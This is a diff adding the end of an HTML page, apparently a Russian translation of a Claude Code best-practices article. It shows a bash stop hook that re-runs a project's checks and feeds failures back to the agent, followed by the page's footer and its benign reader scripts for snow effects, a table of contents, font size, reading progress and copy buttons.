+#!/bin/bash
+# .claude/hooks/on-stop.sh
+
+# Only do this in a cloud session
+[ "$CLAUDE_CODE_REMOTE" = "true" ] || exit 0
+cd "$CLAUDE_PROJECT_DIR" || exit 2
+
+# Your checks pass, so Claude can stop
+if bash scripts/check.sh > /tmp/check.log 2>&1 < /dev/null; then
+  rm -f /tmp/check.tries; exit 0
+fi
+
+# Still failing after three tries, so let Claude stop
+echo try >> /tmp/check.tries
+if [ "$(wc -l < /tmp/check.tries)" -gt 3 ]; then
+  rm -f /tmp/check.tries
+  echo '{"systemMessage": "scripts/check.sh is still failing after three tries"}'
+  exit 0
+fi
+
+# Show Claude what failed, and send it back
+echo "scripts/check.sh failed:" >&2
+tail -n 80 /tmp/check.log | tail -c 8000 >&2
+echo "If a check is wrong or you can't reach something, don't work around it. Say what's blocking you." >&2
+echo "Checks failed"
+exit 2
+```</pre>
+          </div>
+
+          <p>
+            Вы также можете заглянуть в наши <a href="https://code.claude.com/docs/en/best-practices" target="_blank" rel="noopener">лучшие практики в документации</a> или посмотреть <a href="https://youtu.be/vlfCjWuv4es" target="_blank" rel="noopener">мой доклад</a> на эту тему.
+          </p>
+        </section>
+
+        <footer class="book-footer">
+          <span>Перевод статьи Лидии Халли · Anthropic / claude.dev (16 дек 2026)</span>
+          <a href="https://claude.dev/blog/rethinking-claude-code-best-practices" target="_blank" rel="noopener">Оригинал статьи ↗</a>
+        </footer>
+      </article>
+    </div>
+  </main>
+
+  <!-- Mobile TOC Bottom Sheet -->
+  <div class="toc-backdrop" id="toc-backdrop"></div>
+  <aside class="toc-drawer" id="toc-drawer" aria-label="Оглавление">
+    <div class="toc-drawer-head">
+      <span>Оглавление</span>
+      <button class="ctrl-btn" id="toc-close-btn" type="button">Закрыть</button>
+    </div>
+    <nav class="toc-drawer-list" id="mobile-toc"></nav>
+  </aside>
+
+  <!-- Resume Reading Toast -->
+  <div class="resume-toast" id="resume-toast" role="status" aria-live="polite">
+    <span id="resume-label">Продолжить чтение с 0%</span>
+    <button type="button" id="resume-go">Перейти</button>
+    <button type="button" class="dismiss" id="resume-dismiss" aria-label="Скрыть">✕</button>
+  </div>
+
+  <script>
+    (() => {
+      const STORAGE_SCROLL = "cc_book_scroll_v1";
+      const STORAGE_FONT = "cc_book_font_v1";
+      const STORAGE_SNOW = "cc_book_snow_v1";
+
+      /* 1. Gentle Anthropic Winter Snow (sparse, soft, low CPU/battery) */
+      const canvas = document.getElementById("snow-canvas");
+      const ctx = canvas.getContext("2d");
+      const snowBtn = document.getElementById("snow-toggle");
+      const reduceMotion = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+      let snowEnabled = !reduceMotion && localStorage.getItem(STORAGE_SNOW) !== "0";
+      let flakes = [];
+      let w = 0, h = 0, dpr = 1, rafId = null, lastTime = 0;
+
+      function syncSnowState() {
+        document.documentElement.classList.toggle("snow-off", !snowEnabled);
+        snowBtn.classList.toggle("active", snowEnabled);
+        localStorage.setItem(STORAGE_SNOW, snowEnabled ? "1" : "0");
+        if (snowEnabled && !rafId) {
+          lastTime = performance.now();
+          rafId = requestAnimationFrame(tick);
+        } else if (!snowEnabled && rafId) {
+          cancelAnimationFrame(rafId);
+          rafId = null;
+        }
+      }
+
+      function initFlakes() {
+        dpr = Math.min(window.devicePixelRatio || 1, 2);
+        w = window.innerWidth;
+        h = window.innerHeight;
+        canvas.width = Math.floor(w * dpr);
+        canvas.height = Math.floor(h * dpr);
+        ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
+
+        const count = Math.max(28, Math.min(62, Math.floor((w * h) / 18000)));
+        flakes = Array.from({ length: count }, () => ({
+          x: Math.random() * w,
+          y: Math.random() * h,
+          r: 0.75 + Math.random() * 1.45,
+          vy: 14 + Math.random() * 24,
+          vx: (Math.random() - 0.5) * 8,
+          phase: Math.random() * Math.PI * 2,
+          sway: 6 + Math.random() * 12,
+          alpha: 0.14 + Math.random() * 0.34
+        }));
+      }
+
+      function tick(now) {
+        if (!snowEnabled) { rafId = null; return; }
+        const dt = Math.min(0.05, (now - lastTime) / 1000);
+        lastTime = now;
+
+        ctx.clearRect(0, 0, w, h);
+        for (let i = 0; i < flakes.length; i++) {
+          const f = flakes[i];
+          f.phase += dt * 0.7;
+          f.y += f.vy * dt;
+          f.x += (f.vx + Math.sin(f.phase) * f.sway * 0.35) * dt;
+
+          if (f.y > h + 6) {
+            f.y = -6;
+            f.x = Math.random() * w;
+          }
+          if (f.x < -8) f.x = w + 8;
+          if (f.x > w + 8) f.x = -8;
+
+          ctx.beginPath();
+          ctx.arc(f.x, f.y, f.r, 0, Math.PI * 2);
+          ctx.fillStyle = `rgba(250, 249, 245, ${f.alpha.toFixed(2)})`;
+          ctx.fill();
+        }
+        rafId = requestAnimationFrame(tick);
+      }
+
+      initFlakes();
+      window.addEventListener("resize", initFlakes, { passive: true });
+      document.addEventListener("visibilitychange", () => {
+        if (document.hidden && rafId) {
+          cancelAnimationFrame(rafId);
+          rafId = null;
+        } else if (!document.hidden && snowEnabled && !rafId) {
+          lastTime = performance.now();
+          rafId = requestAnimationFrame(tick);
+        }
+      });
+      snowBtn.addEventListener("click", () => {
+        snowEnabled = !snowEnabled;
+        syncSnowState();
+      });
+      syncSnowState();
+
+      /* 2. Build Desktop & Mobile TOC from sections */
+      const sections = Array.from(document.querySelectorAll(".art-section[data-toc]"));
+      const desktopToc = document.getElementById("desktop-toc");
+      const mobileToc = document.getElementById("mobile-toc");
+
+      sections.forEach((sec, idx) => {
+        const prefix = idx === sections.length - 1 ? "└" : "├";
+        const title = sec.getAttribute("data-toc");
+        const href = "#" + sec.id;
+
+        [desktopToc, mobileToc].forEach((container) => {
+          const a = document.createElement("a");
+          a.href = href;
+          a.dataset.target = sec.id;
+          a.innerHTML = `<span class="br">${prefix}</span><span>${title}</span>`;
+          container.appendChild(a);
+        });
+      });
+
+      /* 3. Mobile TOC Drawer */
+      const backdrop = document.getElementById("toc-backdrop");
+      const drawer = document.getElementById("toc-drawer");
+      const openTocBtn = document.getElementById("toc-open-btn");
+      const closeTocBtn = document.getElementById("toc-close-btn");
+
+      function setDrawer(open) {
+        backdrop.classList.toggle("open", open);
+        drawer.classList.toggle("open", open);
+        document.body.style.overflow = open ? "hidden" : "";
+      }
+      openTocBtn.addEventListener("click", () => setDrawer(true));
+      closeTocBtn.addEventListener("click", () => setDrawer(false));
+      backdrop.addEventListener("click", () => setDrawer(false));
+      mobileToc.addEventListener("click", (e) => {
+        if (e.target.closest("a")) setDrawer(false);
+      });
+
+      /* 4. Font size adjustment (persisted) */
+      const sizes = [15, 16.5, 18, 19.5, 21];
+      let sizeIdx = Number(localStorage.getItem(STORAGE_FONT));
+      if (!Number.isInteger(sizeIdx) || sizeIdx < 0 || sizeIdx >= sizes.length) sizeIdx = 1;
+
+      function applyFont() {
+        document.documentElement.style.setProperty("--reader-size", sizes[sizeIdx] + "px");
+        localStorage.setItem(STORAGE_FONT, String(sizeIdx));
+      }
+      applyFont();
+
+      document.getElementById("font-dec").addEventListener("click", () => {
+        if (sizeIdx > 0) { sizeIdx--; applyFont(); }
+      });
+      document.getElementById("font-inc").addEventListener("click", () => {
+        if (sizeIdx < sizes.length - 1) { sizeIdx++; applyFont(); }
+      });
+
+      /* 5. Reading progress + active TOC highlight + save scroll position */
+      const topProg = document.getElementById("top-prog");
+      const topPct = document.getElementById("top-pct");
+      const railBar = document.getElementById("rail-bar");
+      const railPct = document.getElementById("rail-pct");
+      const allTocLinks = Array.from(document.querySelectorAll(".toc-tree a, .toc-drawer-list a"));
+      let saveTimer = null;
+
+      function updateProgress() {
+        const docH = document.documentElement.scrollHeight - window.innerHeight;
+        const pct = docH > 0 ? Math.min(100, Math.max(0, Math.round((window.scrollY / docH) * 100))) : 0;
+        topProg.style.width = pct + "%";
+        topPct.textContent = pct + "%";
+        railPct.textContent = pct + "%";
+
+        const filled = Math.round(pct / 10);
+        railBar.innerHTML = `<b>${"█".repeat(filled)}</b>${"░".repeat(10 - filled)}`;
+
+        let activeId = sections[0].id;
+        const offset = 140;
+        for (const s of sections) {
+          if (s.getBoundingClientRect().top <= offset) activeId = s.id;
+        }
+        allTocLinks.forEach((a) => a.classList.toggle("on", a.dataset.target === activeId));
+
+        clearTimeout(saveTimer);
+        saveTimer = setTimeout(() => {
+          if (window.scrollY > 180) {
+            localStorage.setItem(STORAGE_SCROLL, JSON.stringify({ y: window.scrollY, pct }));
+          }
+        }, 350);
+      }
+
+      window.addEventListener("scroll", updateProgress, { passive: true });
+      updateProgress();
+
+      /* 6. Offer to resume reading if saved */
+      try {
+        const saved = JSON.parse(localStorage.getItem(STORAGE_SCROLL) || "null");
+        if (saved && saved.y > 280 && saved.pct >= 4 && saved.pct < 98 && window.scrollY < 100 && !location.hash) {
+          const toast = document.getElementById("resume-toast");
+          document.getElementById("resume-label").textContent = `Продолжить с ${saved.pct}%`;
+          toast.classList.add("show");
+          document.getElementById("resume-go").addEventListener("click", () => {
+            window.scrollTo({ top: saved.y, behavior: "smooth" });
+            toast.classList.remove("show");
+          });
+          document.getElementById("resume-dismiss").addEventListener("click", () => {
+            toast.classList.remove("show");
+          });
+        }
+      } catch {}
+
+      /* 7. Copy buttons for every code & prompt block */
+      document.querySelectorAll(".art-code").forEach((box) => {
+        const btn = box.querySelector(".copy-btn");
+        const pre = box.querySelector("pre");
+        if (!btn || !pre) return;
+        btn.addEventListener("click", async () => {
+          const text = pre.innerText;
+          try {
+            await navigator.clipboard.writeText(text);
+          } catch {
+            const ta = document.createElement("textarea");
+            ta.value = text;
+            ta.style.position = "fixed";
+            ta.style.opacity = "0";
+            document.body.appendChild(ta);
+            ta.select();
+            document.execCommand("copy");
+            ta.remove();
+          }
+          btn.textContent = "Скопировано ✓";
+          btn.classList.add("copied");
+          setTimeout(() => {
+            btn.textContent = "Копировать";
+            btn.classList.remove("copied");
+          }, 1800);
+        });
+      });
+    })();
+  </script>
+</body>
+</html>
